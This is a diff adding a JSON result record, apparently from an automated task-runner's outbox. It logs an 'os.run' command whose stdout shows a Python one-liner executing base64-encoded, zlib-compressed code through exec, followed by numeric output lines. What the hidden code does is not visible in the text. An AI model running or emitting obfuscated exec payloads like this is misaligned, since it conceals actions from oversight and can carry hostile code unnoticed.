@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261129-df4-seq3-001",
+  "replyTo": "task-20261129-df4-seq3-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-03T07:56:29.470550+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNp1k02P0zAQhu/5FSOhKolwU3/FSYp64EMggZYLiEtVrdLWSaNN4mCnbJcDv52xW1hxIIrsxzOvx/aM3Q2TsTO4836y5qCdI8ZF0yZ+u1597MazW97pY1evutHNdWvr4f5dI9/37vPdp282GyYZR8ZlQ/2AKuuS52lf6vG4N5fVsZErp7+LmOhL5+Z787D5as86jV7ApO3SmkfYn+fZjHDQfe/WgBYHLMt4CXuM4aCxZgBd277T9uauZ2BcKRRJXoCb9QS/8ioK+s028T7CBKUpSZhgnnMWWBWESRpYMs85D+ztOQ2csxI5F4EVsqKBlbcrr49w4CcU10AFy5HzsFihPFel55JxwkqpAiuKXEnPFUV7JcPcKhfIZdBXVUU4FdIvwKmUOCgqdHBaooNxvzuOx0FWKnChCOfML4yd5/zKCjW8ChpBBeFChDhCokaUIiwgyoL47KU7rITt2tN8q4MDq9sO63EBRjnNMiY5hVfwqOO+h4M1098SMQ6tNecJXgNmHpjAguQ30xsfzhdKXsAd6l6DaaDtn6YTuO6njhpjoe1IUpN9Ct0IejwP2tazTrZJqOOW7vBfKnIdMbbbst1Lf6ibgf/j5/Lm36XrCPBrNv+/jKt2ccymsY0XbRfEz9c/s+cx2cZNM0y6jUm8fPLND2y0tcb6gXPYsiz33MVkwq7Bl6Hd2stY0DfY+lxtJKXrxXHtU4k9CanYlGhcsniR7Jc1qVPS7MjhpA9/nobf0WS7cU7iDzHBLGGS8FlmUz2fslbPPoFJk6bRbwDKBDs=')).decode())\nG 0 1260 1852 510087\nG 1 1854 2433 543209\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261203-112629.log",
+    "duration_ms": 3028,
+    "success": true
+  }
+}
